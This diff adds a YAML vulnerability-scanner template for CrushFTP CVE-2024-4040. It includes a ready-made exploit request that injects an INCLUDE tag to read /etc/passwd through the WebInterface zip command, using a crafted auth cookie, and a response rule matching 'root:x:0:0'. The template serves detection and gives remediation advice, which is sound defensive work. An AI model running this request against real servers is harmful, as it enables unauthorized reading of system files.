@@ -1,0 +1,69 @@
+Id:
+VulnIde: 'vuln-Tss-21017'
+Name: 'CrushFTP-服务器端模板注入漏洞(CVE-2024-4040)（同结构参数变体合并 x2）'
+CVEId: 'CVE-2024-4040'
+PrivilegeVuln: 0
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: GET
+    Url: '/WebInterface/function/?command=zip&c2f=$payload&path=%3CINCLUDE%3E/etc/passwd%3C/INCLUDE%3E&names=*'
+    Headers: |-
+      Cookie: currentAuth=cmoq; CrushAuth=1714105267101_JPvw9GHyNJiuKRNHCosYoXXRjkcmoq
+    Payloads:
+      - 'cmoq'
+      - '7HhJ'
+    PayloadVar: payload
+    Remark: '同 URL 结构多参数变体合并（2 个 payload 枚举，命中即停）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      root:x:0:0
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '7.5'
+CvssVector: ""
+AffectedProducts: '多参数变体合并模板（成员见合并报告）'
+Description: |-
+  【合并说明】本模板由 2 个"同请求结构、不同参数值"的语料模板合并而来，共用请求路径 /WebInterface/function/，参数值差异以 Payloads 枚举（$payload 变量）多轮请求，命中即停。
+  【原始成员】
+  - vuln-cve-2024-4040-2.yaml | CrushFTP-服务器端模板注入漏洞(CVE-2024-4040)
+  - vuln-Tss-1030-2.yaml | CrushFTP 服务器端 模板注入漏洞
+  
+  【语料来源】xsssql 合并优化（合并报告见 merge_report.json）
+Solution: |-
+  对文件路径参数做白名单校验并规范化（拒绝 `..`）；不要用用户输入直接拼接文件路径；Web 进程以最小权限运行、限制可读目录。
+AddTime: 2026-11-15T00:00:00+08:00
+References: |-
+  https://nvd.nist.gov/vuln/detail/CVE-2024-4040 https://www.yuque.com/lemonlove7/wiki/dbkquc3i7d7eg4z8
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: CrushFTP-服务器端模板注入漏洞(CVE-2024-4040)（同结构参数变体合并 x2）
+    Description: |
+      【合并说明】本模板由 2 个"同请求结构、不同参数值"的语料模板合并而来，共用请求路径 /WebInterface/function/，参数值差异以 Payloads 枚举（$payload 变量）多轮请求，命中即停。
+      【原始成员】
+      - vuln-cve-2024-4040-2.yaml | CrushFTP-服务器端模板注入漏洞(CVE-2024-4040)
+      - vuln-Tss-1030-2.yaml | CrushFTP 服务器端 模板注入漏洞
+      
+      【语料来源】xsssql 合并优化（合并报告见 merge_report.json）
+      【判定依据】响应体命中 MatchRules 特征组合（见判定规则留痕）即判定存在漏洞。
+    Solution: |
+      对文件路径参数做白名单校验并规范化（拒绝 `..`）；不要用用户输入直接拼接文件路径；Web 进程以最小权限运行、限制可读目录。
+    AffectedProducts: 多参数变体合并模板
+  en:
+    Name: Merged parameter-variant template (x2)
+    Description: |
+      Merged from 2 corpus templates sharing the same request structure with different parameter values; parameter differences are enumerated via Payloads ($payload), stop on hit.
+    Solution: |
+      Upgrade and harden the affected component.
+    AffectedProducts: ""
